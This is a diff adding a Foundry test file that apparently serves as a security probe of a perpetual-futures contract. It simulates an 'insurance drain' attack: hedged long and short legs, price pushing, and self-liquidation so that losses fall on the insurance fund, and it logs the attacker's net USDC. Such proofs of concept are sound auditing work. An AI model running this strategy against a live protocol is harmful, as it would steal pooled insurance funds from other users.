@@ -1,0 +1,382 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {Vm} from "forge-std/Vm.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+/// Economic probe: is the "silent insurance drain" (hedged wash + self-liquidation) profitable?
+contract InsurancePrizeEcon is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    uint256 public T; // wall clock (block.timestamp is CSE'd by solc inside loops)
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        T = block.timestamp;
+    }
+
+    function tick_(uint256 dt) internal {
+        T += dt;
+        vm.warp(T);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function bigMaker() internal returns (uint256) {
+        fund(MAKER_2_OPENER, 8_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        return perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 4_000_000e6,
+                tickLower: 30000,
+                tickUpper: 48000,
+                liquidity: 40_000_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+    }
+
+    function seedInsurance(uint128 amt) internal {
+        fund(DONOR, amt);
+        vm.prank(DONOR);
+        perp.donate(amt);
+    }
+
+    function snap_(string memory tag) internal view {
+        console2.log(tag, spot(), perp.feeFund().insurance, perp.solvencyState().badDebt);
+    }
+
+    /* -------------------------------------------------------------------
+       Attack: thin-margin LONG (leg A) + fat SHORT (leg B) that walks the
+       price down over successive blocks; self-liquidate A so its shortfall
+       lands on insurance; then unwind B. Net USDC of the attacker is the
+       whole question.
+       ------------------------------------------------------------------- */
+    function test_attackerIsSoleMaker() public {
+        _attack(200e6, true);
+    }
+
+    function _attack(uint128 aPerps, bool attackerIsMaker) internal {
+        T = block.timestamp;
+        uint256 makerId;
+        fund(ATTACKER, 200_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+        if (attackerIsMaker) {
+            vm.prank(ATTACKER);
+            makerId = perp.openMaker(
+                OpenMakerParams({
+                    holder: ATTACKER, margin: 4_000_000e6, tickLower: 30000, tickUpper: 48000,
+                    liquidity: 40_000_000_000, maxAmt0In: MAX_AMT0_IN, maxAmt1In: MAX_AMT1_IN
+                })
+            );
+        } else {
+            bigMaker();
+        }
+        tick_(1 hours);
+        perp.touch();
+        seedInsurance(1_000_000e6);
+        uint256 ins0 = perp.feeFund().insurance;
+
+        // A: long at ~12.5% margin, built in staged chunks (price-impact band)
+        uint128 aMargin = uint128(uint256(aPerps) * 50 * 125 / 1000);
+        uint128 firstChunk = aPerps > 150e6 ? 150e6 : aPerps;
+        vm.prank(ATTACKER);
+        uint256 idA = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: aMargin, perpDelta: int256(uint256(firstChunk)), amt1Limit: MAX_AMT1_IN})
+        );
+        int256 toAdd = int256(uint256(aPerps - firstChunk));
+        for (uint256 i; i < 100 && toAdd > 0; ++i) {
+            tick_(1 hours);
+            perp.touch();
+            int256 chunk = toAdd > 150e6 ? int256(150e6) : toAdd;
+            bool done;
+            while (chunk >= 1e6 && !done) {
+                uint256 sn = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(AdjustTakerParams({posId: idA, perpDelta: chunk, marginDelta: 0, amt1Limit: MAX_AMT1_IN}))
+                { done = true; toAdd -= chunk; }
+                catch { vm.revertToState(sn); vm.warp(T); chunk /= 2; }
+            }
+            if (!done) break;
+        }
+        console2.log("A built (perps/spot)", uint256(int256(perp.positions(idA).delta.amount0())), spot());
+
+        // B: opposite leg, built the same way
+        uint256 idB;
+        {
+            uint128 bFirst = aPerps > 150e6 ? 150e6 : aPerps;
+            vm.prank(ATTACKER);
+            idB = perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: -int256(uint256(bFirst)), amt1Limit: MIN_AMT1_OUT})
+            );
+            int256 bAdd = int256(uint256(aPerps - bFirst));
+            for (uint256 i; i < 100 && bAdd > 0; ++i) {
+                tick_(1 hours);
+                perp.touch();
+                int256 chunk = bAdd > 150e6 ? int256(150e6) : bAdd;
+                bool done;
+                while (chunk >= 1e6 && !done) {
+                    uint256 sn = vm.snapshotState();
+                    vm.prank(ATTACKER);
+                    try perp.adjustTaker(AdjustTakerParams({posId: idB, perpDelta: -chunk, marginDelta: 0, amt1Limit: MIN_AMT1_OUT}))
+                    { done = true; bAdd -= chunk; }
+                    catch { vm.revertToState(sn); vm.warp(T); chunk /= 2; }
+                }
+                if (!done) break;
+            }
+        }
+
+        bool liquidated;
+        uint256 pushedTotal;
+        for (uint256 i; i < 60; ++i) {
+            tick_(1 hours);
+            perp.touch();
+            int256 size = 1000e6;
+            bool pushed;
+            while (size >= 2e6 && !pushed) {
+                uint256 sn = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(
+                    AdjustTakerParams({posId: idB, perpDelta: -size, marginDelta: 0, amt1Limit: MIN_AMT1_OUT})
+                ) { pushed = true; pushedTotal += uint256(size); }
+                catch { vm.revertToState(sn); vm.warp(T); size /= 2; }
+            }
+            if (!pushed) break;
+            vm.prank(ATTACKER);
+            try perp.liquidateTaker(idA, ATTACKER, uint128(uint256(int256(perp.positions(idA).delta.amount0())))) { liquidated = true; break; } catch {}
+        }
+        console2.log("liquidated / pushed / spot", liquidated, pushedTotal, spot());
+        console2.log("insurance consumed ", ins0 - perp.feeFund().insurance);
+
+        // unwind B
+        int256 remaining = -perp.positions(idB).delta.amount0();
+        for (uint256 i; i < 200 && remaining > 0; ++i) {
+            tick_(1 hours);
+            perp.touch();
+            int256 chunk = remaining;
+            bool done;
+            while (chunk >= 1e6 && !done) {
+                uint256 sn = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(AdjustTakerParams({posId: idB, perpDelta: chunk, marginDelta: 0, amt1Limit: MAX_AMT1_IN}))
+                { done = true; remaining -= chunk; }
+                catch { vm.revertToState(sn); vm.warp(T); chunk /= 2; }
+            }
+            if (!done) break;
+        }
+        console2.log("B leftover         ", uint256(remaining), spot());
+
+        if (attackerIsMaker) {
+            // pull all maker liquidity, then close any residual taker exposure
+            tick_(1 hours);
+            perp.touch();
+            vm.prank(ATTACKER);
+            try perp.adjustMaker(AdjustMakerParams({
+                posId: makerId, liquidityDelta: -int128(40_000_000_000), marginDelta: 0, amt0Limit: 0, amt1Limit: 0
+            })) {} catch { console2.log("maker close failed"); }
+            int256 res = -perp.positions(makerId).delta.amount0();
+            if (res != 0) {
+                for (uint256 i; i < 200 && (res > 0 ? res > 0 : res < 0); ++i) {
+                    tick_(1 hours);
+                    perp.touch();
+                    int256 chunk = res;
+                    bool done;
+                    while ((chunk > 0 ? chunk : -chunk) >= 1e6 && !done) {
+                        uint256 sn = vm.snapshotState();
+                        vm.prank(ATTACKER);
+                        try perp.adjustTaker(AdjustTakerParams({posId: makerId, perpDelta: chunk, marginDelta: 0, amt1Limit: chunk > 0 ? MAX_AMT1_IN : MIN_AMT1_OUT}))
+                        { done = true; res -= chunk; }
+                        catch { vm.revertToState(sn); vm.warp(T); chunk /= 2; }
+                    }
+                    if (!done) break;
+                }
+            }
+            console2.log("maker residual     ", uint256(res > 0 ? res : -res));
+        }
+
+        int256 net = int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(start);
+        console2.log("ATTACKER NET USDC  ");
+        console2.logInt(net);
+        console2.log("badDebt / insurance", perp.solvencyState().badDebt, perp.feeFund().insurance);
+    }
+
+    function test_hedgedWashSelfLiquidation() public {
+        bigMaker();
+        tick_(1 hours);
+        perp.touch();
+
+        seedInsurance(1_000_000e6);
+        snap_("start  p/ins/bd    ");
+
+        fund(ATTACKER, 50_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+        uint256 ins0 = perp.feeFund().insurance;
+
+        // leg A: long 200 perps (~$10.4k notional) at the initial-margin floor
+        vm.prank(ATTACKER);
+        uint256 idA = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 1_250e6, perpDelta: 200e6, amt1Limit: MAX_AMT1_IN})
+        );
+        console2.log("A margin           ", perp.positions(idA).margin);
+        snap_("after A            ");
+
+        // leg B: short, fat margin, drives price down
+        vm.prank(ATTACKER);
+        uint256 idB = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 5_000_000e6, perpDelta: -400e6, amt1Limit: MIN_AMT1_OUT})
+        );
+        snap_("after B            ");
+
+        bool liquidated;
+        uint256 pushedTotal;
+        for (uint256 i; i < 30; ++i) {
+            tick_(1 hours); // >= 6 EMA windows: EMA fully catches up to spot
+            perp.touch();
+
+            int256 size = 400e6;
+            bool pushed;
+            while (size >= 2e6 && !pushed) {
+                uint256 sn = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(
+                    AdjustTakerParams({posId: idB, perpDelta: -size, marginDelta: 0, amt1Limit: MIN_AMT1_OUT})
+                ) {
+                    pushed = true;
+                    pushedTotal += uint256(size);
+                } catch {
+                    vm.revertToState(sn);
+                    vm.warp(T);
+                    size /= 2;
+                }
+            }
+            if (!pushed) {
+                console2.log("no further push possible, round", i);
+                break;
+            }
+            console2.log("round / push / spot", i, uint256(size), spot());
+
+            vm.prank(ATTACKER);
+            try perp.liquidateTaker(idA, ATTACKER, 200e6) {
+                console2.log("SELF-LIQUIDATED A at round", i);
+                liquidated = true;
+                break;
+            } catch {}
+        }
+        console2.log("liquidated A?      ", liquidated);
+        console2.log("total perps pushed ", pushedTotal);
+        snap_("after liq          ");
+
+        // unwind B fully, staged (price-impact band + EMA recovery)
+        int256 remaining = -perp.positions(idB).delta.amount0();
+        for (uint256 i; i < 200 && remaining > 0; ++i) {
+            tick_(1 hours);
+            perp.touch();
+            int256 chunk = remaining;
+            bool done;
+            while (chunk >= 1e6 && !done) {
+                uint256 sn = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(
+                    AdjustTakerParams({posId: idB, perpDelta: chunk, marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+                ) {
+                    done = true;
+                    remaining -= chunk;
+                } catch {
+                    vm.revertToState(sn);
+                    vm.warp(T);
+                    chunk /= 2;
+                }
+            }
+            if (!done) break;
+        }
+        snap_("after B unwind     ");
+        console2.log("B leftover perps   ", uint256(remaining));
+        console2.log("B margin left      ", perp.positions(idB).margin);
+
+        int256 net = int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(start);
+        console2.log("ATTACKER NET USDC  ");
+        console2.logInt(net);
+        console2.log("insurance consumed ", ins0 - perp.feeFund().insurance);
+        console2.log("badDebt after      ", perp.solvencyState().badDebt);
+        FeeFund memory ff = perp.feeFund();
+        // protocol+creator = 0.02% of swap volume -> implied volume, LP donation = 1% of it
+        uint256 vol = (uint256(ff.protocolFees) + uint256(ff.creatorFees)) * 1e6 / 200; // /0.0002
+        console2.log("implied swap volume", vol);
+        console2.log("implied LP fee paid", vol / 100);
+        console2.log("prot+creator fees  ", uint256(ff.protocolFees) + uint256(ff.creatorFees));
+    }
+
+    /* -------------------------------------------------------------------
+       Baseline: pure round trip cost (open + close, no manipulation).
+       ------------------------------------------------------------------- */
+    function test_roundTripCost() public {
+        bigMaker();
+        tick_(1 hours);
+        perp.touch();
+
+        fund(ATTACKER, 20_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+
+        vm.prank(ATTACKER);
+        uint256 id = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 100_000e6, perpDelta: 200e6, amt1Limit: MAX_AMT1_IN})
+        );
+        int256 notional = -perp.positions(id).delta.amount1();
+        vm.prank(ATTACKER);
+        perp.adjustTaker(AdjustTakerParams({posId: id, perpDelta: -200e6, marginDelta: 0, amt1Limit: MIN_AMT1_OUT}));
+
+        console2.log("notional (USD)     ", uint256(notional));
+        console2.log("round trip cost    ");
+        console2.logInt(int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(start));
+    }
+
+    /* -------------------------------------------------------------------
+       How far can a single block move the AMM price?
+       ------------------------------------------------------------------- */
+    function test_oneBlockBand() public {
+        bigMaker();
+        tick_(1 hours);
+        perp.touch();
+        console2.log("spot before        ", spot());
+
+        fund(ATTACKER, 50_000_000e6);
+        int256 size = 2000e6;
+        bool ok_;
+        while (size >= 1e6 && !ok_) {
+            uint256 sn = vm.snapshotState();
+            vm.prank(ATTACKER);
+            try perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 20_000_000e6, perpDelta: -size, amt1Limit: MIN_AMT1_OUT})
+            ) {
+                ok_ = true;
+            } catch {
+                vm.revertToState(sn);
+                vm.warp(T);
+                size = size * 3 / 4;
+            }
+        }
+        console2.log("max one-block push ", uint256(size), spot());
+    }
+}
